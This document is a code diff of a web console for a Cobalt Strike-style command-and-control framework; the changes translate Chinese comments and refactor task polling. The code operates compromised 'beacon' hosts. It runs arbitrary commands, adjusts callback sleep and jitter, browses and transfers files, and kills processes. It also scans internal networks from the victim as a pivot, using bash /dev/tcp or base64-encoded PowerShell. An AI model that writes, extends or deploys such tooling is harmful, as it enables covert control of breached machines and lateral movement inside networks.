@@ -1,10 +1,10 @@
 "use client";
 
-// c2-console.tsx — Cobalt Strike-style C2 Console (full session features)：
-//   Session table（external IP/internal IP/hostname/OS/architecture/user/heartbeat/last callback/notes）
-//   选中会话 → 功能面板 Tab：Interact（Beacon Console）/ Files（File browser，
-//   原生 download/upload 二进制安全）/ Process（Processes+kill）/ Network（内网扫描+netstat）
-//   Built-in commands:sleep N（原生任务）/ getuid / ps / clear / help；Row actions:Note / Remove（下线）
+// c2-console.tsx — Cobalt Strike-style C2 console (full session features):
+//   Session table (external IP/internal IP/hostname/OS/architecture/user/heartbeat/last callback/notes)
+//   Select a session → feature tabs: Interact (Beacon Console) / Files (file browser,
+//   native download/upload, binary-safe) / Process (processes + kill) / Network (internal scan + netstat)
+//   Built-in commands: sleep N (native task) / getuid / ps / clear / help; row actions: Note / Remove (decommission)
 import React from "react";
 import { CardContent } from "@/components/ui/card";
 import { Button } from "@/components/ui/button";
@@ -40,68 +40,95 @@ interface BeaconRow {
 
 type Panel = "interact" | "files" | "process" | "network" | "plugins" | "sysinfo" | "schedule" | "audit" | "graph" | "shell" | "tunnel" | "autopilot";
 
-// useTask 下发任务并轮询到 output（600ms 轮询，默认 15s 兜底）。
+// useTask dispatches a task and polls until output arrives (600ms polling, 15s default ceiling).
 function useTask(beaconId: string) {
   const [busy, setBusy] = React.useState(false);
-  const pollRef = React.useRef<ReturnType<typeof setInterval> | null>(null);
-  React.useEffect(() => () => { if (pollRef.current) clearInterval(pollRef.current); }, []);
+  const pollRef = React.useRef<ReturnType<typeof setTimeout> | null>(null);
+  const timeoutRef = React.useRef<ReturnType<typeof setTimeout> | null>(null);
+  const generationRef = React.useRef(0);
+
+  React.useEffect(() => () => {
+    generationRef.current++;
+    if (pollRef.current) clearTimeout(pollRef.current);
+    if (timeoutRef.current) clearTimeout(timeoutRef.current);
+  }, []);
 
   const run = async (type: string, args: Record<string, unknown>, timeoutMS = 15000): Promise<{ output: string; error?: string }> => {
-    if (pollRef.current) clearInterval(pollRef.current);
+    const generation = ++generationRef.current;
+    if (pollRef.current) clearTimeout(pollRef.current);
+    if (timeoutRef.current) clearTimeout(timeoutRef.current);
     setBusy(true);
+
+    const isCurrentRun = () => generationRef.current === generation;
+    const clearTimers = () => {
+      if (pollRef.current) clearTimeout(pollRef.current);
+      if (timeoutRef.current) clearTimeout(timeoutRef.current);
+      pollRef.current = null;
+      timeoutRef.current = null;
+    };
+
     try {
       const r = await api.c2Task(beaconId, type, args);
+      if (!isCurrentRun()) return { output: "", error: "Task polling cancelled" };
       const tid = r.data?.task_id;
       if (!tid) throw new Error("No task ID");
+
       return await new Promise<{ output: string; error?: string }>((resolve) => {
+        const settle = (result: { output: string; error?: string }) => {
+          if (!isCurrentRun()) return;
+          clearTimers();
+          setBusy(false);
+          resolve(result);
+        };
+
         const poll = async () => {
+          if (!isCurrentRun()) return;
           try {
             const t = await api.c2Tasks(beaconId, tid);
+            if (!isCurrentRun()) return;
             const arr = t.data || [];
             for (const it of arr) {
               const m = it as Record<string, unknown>;
               const mid = String(m.id ?? m.taskId ?? "");
               if (mid !== "" && mid !== tid) continue;
-              const st = String(m.status || "");
-              const o = String(m.output || m.result || "");
-              if (o || st === "completed" || st === "done") {
-                if (pollRef.current) clearInterval(pollRef.current);
-                setBusy(false);
-                resolve({ output: o, error: String(m.error || "") });
+              const status = String(m.status || "");
+              const output = String(m.output || m.result || "");
+              if (output || status === "completed" || status === "done") {
+                settle({ output, error: String(m.error || "") });
                 return;
               }
             }
-          } catch { /* Polling hiccup */ }
-        };
-        setTimeout(poll, 400);
-        pollRef.current = setInterval(poll, 600);
-        setTimeout(() => {
-          if (pollRef.current) {
-            clearInterval(pollRef.current);
-            setBusy(false);
-            resolve({ output: "", error: "Timed out waiting for output (affected by beacon heartbeat interval)" });
+          } catch {
+            // Retry transient polling errors until the overall deadline.
           }
+          if (isCurrentRun()) pollRef.current = setTimeout(poll, 600);
+        };
+
+        pollRef.current = setTimeout(poll, 400);
+        timeoutRef.current = setTimeout(() => {
+          settle({ output: "", error: "Timed out waiting for output (affected by beacon heartbeat interval)" });
         }, timeoutMS);
       });
     } catch (e) {
-      setBusy(false);
+      if (isCurrentRun()) {
+        clearTimers();
+        setBusy(false);
+      }
       return { output: "", error: e instanceof Error ? e.message : String(e) };
     }
   };
-
-  const exec = (cmd: string) => run("exec", { cmd });
-  return { busy, run, exec };
+  return { busy, exec: (cmd: string) => run("exec", { cmd }), run };
 }
 
 function timeAgo(iso?: string): string {
   if (!iso) return "-";
-  const t = new Date(iso).getTime();
-  if (Number.isNaN(t)) return String(iso).slice(5, 16);
-  const s = Math.max(0, Math.floor((Date.now() - t) / 1000));
-  if (s < 60) return `${s}s`;
-  if (s < 3600) return `${Math.floor(s / 60)}m`;
-  if (s < 86400) return `${Math.floor(s / 3600)}h`;
-  return `${Math.floor(s / 86400)}d`;
+  const timestamp = new Date(iso).getTime();
+  if (Number.isNaN(timestamp)) return String(iso).slice(5, 16);
+  const seconds = Math.max(0, Math.floor((Date.now() - timestamp) / 1000));
+  if (seconds < 60) return `${seconds}s`;
+  if (seconds < 3600) return `${Math.floor(seconds / 60)}m`;
+  if (seconds < 86400) return `${Math.floor(seconds / 3600)}h`;
+  return `${Math.floor(seconds / 86400)}d`;
 }
 
 export default function C2Console() {
@@ -131,14 +158,14 @@ export default function C2Console() {
     } catch { /* ignore */ }
   }, []);
 
-  // SSE 实时推送（替代 5s 轮询）+ 10s 兜底Refresh
+  // SSE push in place of 5s polling, plus a 10s fallback refresh
   React.useEffect(() => {
     load();
     const es = new EventSource(`/api/tools/c2/stream`);
     es.addEventListener("sessions", () => load());
     es.addEventListener("graph_update", () => load());
-    es.onerror = () => { /* SSE 断开后靠兜底 */ };
-    const fallback = setInterval(load, 10000); // SSE 断了兜底
+    es.onerror = () => { /* the fallback poll covers an SSE drop */ };
+    const fallback = setInterval(load, 10000); // fallback when SSE drops
     return () => { es.close(); clearInterval(fallback); };
   }, [load, reload]);
 
@@ -165,7 +192,7 @@ export default function C2Console() {
   };
 
   const removeBeacon = async (b: BeaconRow) => {
-    if (!window.confirm(`Disconnect session ${b.hostname}（${b.id.slice(0, 16)}…）？`)) return;
+    if (!window.confirm(`Disconnect session ${b.hostname} (${b.id.slice(0, 16)}…)?`)) return;
     await api.c2Remove(b.id);
     setSel("");
     setReload((x) => x + 1);
@@ -256,7 +283,7 @@ export default function C2Console() {
   );
 }
 
-// ---------- Session feature panel（CS 右键菜单全量） ----------
+// ---------- Session feature panel (the full CS context-menu set) ----------
 
 function SessionPanel({ beacon, panel, setPanel, onClose, onRefresh }: {
   beacon: BeaconRow;
@@ -310,10 +337,10 @@ function SessionPanel({ beacon, panel, setPanel, onClose, onRefresh }: {
   );
 }
 
-// ---------- Interact（Beacon Console） ----------
+// ---------- Interact (Beacon Console) ----------
 
 function InteractPanel({ beacon, onRefresh }: { beacon: BeaconRow; onRefresh: () => void }) {
-  // 命令历史持久化：切 Tab 不丢（sessionStorage per beacon）
+  // Command history persists across tab switches (sessionStorage, per beacon)
   const [out, setOut] = React.useState(() => sessionStorage.getItem(`c2_out_${beacon.id}`) ?? "");
   const [cmd, setCmd] = React.useState("");
   const { busy, exec, run } = useTask(beacon.id);
@@ -342,7 +369,7 @@ function InteractPanel({ beacon, onRefresh }: { beacon: BeaconRow; onRefresh: ()
     }
     if (/^sleep\s+\d+(\.\d+)?(\s+\d+(\.\d+)?)?$/i.test(line)) {
       const m = line.match(/^sleep\s+(\d+(?:\.\d+)?)(?:\s+(\d+(?:\.\d+)?))?$/i)!;
-      append(`beacon> ${line}\n[*] Sent sleep ${m[1]}s（jitter ${m[2] || 0.1}），Takes effect on the next callback.`);
+      append(`beacon> ${line}\n[*] Sent sleep ${m[1]}s (jitter ${m[2] || 0.1}); takes effect on the next callback.`);
       await run("sleep", { interval: parseFloat(m[1]), jitter: m[2] ? parseFloat(m[2]) : 0.1 });
       onRefresh();
       return;
@@ -407,7 +434,7 @@ function InteractPanel({ beacon, onRefresh }: { beacon: BeaconRow; onRefresh: ()
   );
 }
 
-// ---------- Files（CS File browser：原生 download/upload） ----------
+// ---------- Files (CS file browser: native download/upload) ----------
 
 interface FileEntry { perms: string; size: string; date: string; name: string; isDir: boolean }
 
@@ -416,7 +443,7 @@ function parseLs(text: string): FileEntry[] {
   for (const line of text.split("\n")) {
     const cl = line.trim();
     if (!cl || cl.startsWith("total")) continue;
-    // 日期兼容三态：Oct 31 00:10 / 10月31日 00:10 / 2026-10-31 00:10
+    // Three date shapes to tolerate: Oct 31 00:10 / 10月31日 00:10 / 2026-10-31 00:10
     const m = cl.match(/^([\-dlbcps][rwxst\-]{9,})\s+\d+\s+\S+\s+\S+\s+(\d+)\s+(\S+\s+\S+\s+[\d:]+|\d+月\d+日\s+[\d:]+|\d{4}-\d{2}-\d{2}\s+[\d:]+)\s+(.+)$/);
     if (m) {
       const name = m[4].trim().split(" -> ")[0];
@@ -427,8 +454,8 @@ function parseLs(text: string): FileEntry[] {
   return entries;
 }
 
-// parseDirWin 解析 Windows `dir /A` 输出（beacon 已 GBK→UTF-8，文本干净）。
-// 行形如：2026/11/08  00:30    <DIR>          .
+// parseDirWin parses Windows `dir /A` output (the beacon already converts GBK→UTF-8, so the text is clean).
+// Rows look like: 2026/11/08  00:30    <DIR>          .
 //         11/08/2026  09:00 PM         6,868,480 beacon.exe
 function parseDirWin(text: string): FileEntry[] {
   const entries: FileEntry[] = [];
@@ -582,7 +609,7 @@ function FilesPanel({ beacon }: { beacon: BeaconRow }) {
   );
 }
 
-// ---------- Process（Processes + kill） ----------
+// ---------- Process (processes + kill) ----------
 
 function ProcessPanel({ beacon }: { beacon: BeaconRow }) {
   const [raw, setRaw] = React.useState("");
@@ -594,7 +621,7 @@ function ProcessPanel({ beacon }: { beacon: BeaconRow }) {
     setRaw(r.output || r.error || "");
     const es: { pid: string; cmd: string }[] = [];
     if (isWin) {
-      // CSV：\"name.exe\",\"1234\",\"Console\",\"1\",\"12,776 K\"（无表头）
+      // CSV: \"name.exe\",\"1234\",\"Console\",\"1\",\"12,776 K\" (no header row)
       for (const line of (r.output || "").split("\n")) {
         const m = line.match(/^"([^"]+)",\"(\d+)\",\"[^"]*\",\"\d+\",\"([^"]*)\"\s*$/);
         if (m) es.push({ pid: m[2], cmd: `${m[1]}  [mem ${m[3]}]`.slice(0, 90) });
@@ -609,7 +636,7 @@ function ProcessPanel({ beacon }: { beacon: BeaconRow }) {
   };
 
   const kill = async (pid: string) => {
-    if (!window.confirm(`kill -9 ${pid}？`)) return;
+    if (!window.confirm(`kill -9 ${pid}?`)) return;
     await exec(isWin ? `taskkill /F /PID ${pid}` : `kill -9 ${pid}`);
     setTimeout(list, 1500);
   };
@@ -644,7 +671,7 @@ function ProcessPanel({ beacon }: { beacon: BeaconRow }) {
   );
 }
 
-// ---------- Network（Internal network scan + netstat） ----------
+// ---------- Network (internal scan + netstat) ----------
 
 function NetworkPanel({ beacon }: { beacon: BeaconRow }) {
   const [host, setHost] = React.useState("127.0.0.1");
@@ -653,14 +680,14 @@ function NetworkPanel({ beacon }: { beacon: BeaconRow }) {
   const { busy, exec, run } = useTask(beacon.id);
   const isWin = (beacon.osType || "").toLowerCase().includes("win");
 
-  // 以目标机为跳板探测：Linux=bash /dev/tcp 并发；Windows=PowerShell TcpClient
+  // Probe with the target as a pivot: Linux = concurrent bash /dev/tcp; Windows = PowerShell TcpClient
   const scan = async () => {
     const ps = ports.split(",").map((x) => x.trim()).filter(Boolean);
     setOut("[*] Scanning…");
     let r: { output: string; error?: string };
     if (isWin) {
-      // PS 脚本走 -EncodedCommand（base64 UTF-16LE）——-Command "...$var..." 经
-      // cmd /C 会被 PS 命令行层展开吃掉 $ 变量
+      // The PS script goes through -EncodedCommand (base64 UTF-16LE), because -Command "...$var..." run via
+      // cmd /C has its $ variables expanded and eaten by the PS command-line layer
       const script = `foreach($p in @(${ps.join(",")})){ $c=New-Object Net.Sockets.TcpClient; $a=$c.BeginConnect('${host}',$p,$null,$null); if($a.AsyncWaitHandle.WaitOne(900) -and $c.Connected){ Write-Output ('OPEN ${host}:' + $p) }; $c.Close() }; Write-Output 'SCAN-DONE'`;
       let bin = "";
       for (let i = 0; i < script.length; i++) {
